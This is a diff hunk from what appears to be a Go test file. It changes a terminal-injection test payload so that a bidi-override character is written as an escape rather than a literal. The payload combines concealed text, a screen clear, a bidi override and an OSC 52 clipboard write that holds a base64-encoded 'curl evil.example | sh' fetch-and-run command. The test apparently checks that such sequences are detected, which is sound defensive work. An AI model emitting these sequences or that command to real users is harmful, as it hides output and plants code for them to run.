@@ -20,13 +20,13 @@ import (
 
 // rr17Payload: SGR 8 (conceal), clear screen + cursor home, an OSC 52
 // clipboard write (base64 of "curl evil.example | sh") and a bidi override.
-const rr17Payload = "output\x1b[8m\x1b[2J\x1b[H\x1b]52;c;Y3VybCBldmlsLmV4YW1wbGUgfCBzaA==\x07‮"
+const rr17Payload = "output\x1b[8m\x1b[2J\x1b[H\x1b]52;c;Y3VybCBldmlsLmV4YW1wbGUgfCBzaA==\x07\u202e"
 
 func rr17Raw(s string) []string {
 	var raw []string
-	for _, k := range []string{"\x1b[8m", "\x1b[2J", "\x1b]52;", "‮"} {
+	for _, k := range []string{"\x1b[8m", "\x1b[2J", "\x1b]52;", "\u202e"} {
 		if strings.Contains(s, k) {
-			raw = append(raw, strings.NewReplacer("\x1b", "ESC", "‮", "U+202E").Replace(k))
+			raw = append(raw, strings.NewReplacer("\x1b", "ESC", "\u202e", "U+202E").Replace(k))
 		}
 	}
 	return raw
